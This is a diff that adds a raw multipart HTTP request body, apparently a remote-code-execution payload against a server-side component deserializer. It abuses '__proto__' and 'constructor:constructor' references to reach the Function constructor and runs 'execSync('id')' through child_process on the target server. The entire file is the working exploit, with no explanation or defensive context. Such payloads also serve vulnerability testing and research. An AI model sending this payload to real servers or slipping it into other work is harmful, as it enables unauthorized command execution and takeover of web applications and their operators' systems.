@@ -1,0 +1,22 @@
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="0"
+
+{
+    "then": "$1:__proto__:then",
+    "status": "resolved_model",
+    "reason": -1,
+	"a": [],
+    "value": "{\"then\":\"$B1337\"}",
+    "_response": {
+        "_prefix": "var res=process.mainModule.require('child_process').execSync('id').toString();",
+        "_chunks":"$1:__proto__:a",
+        "_formData": {
+            "get": "$1:constructor:constructor"
+        }
+    }
+}
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name="1"
+
+"$@0"
+------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
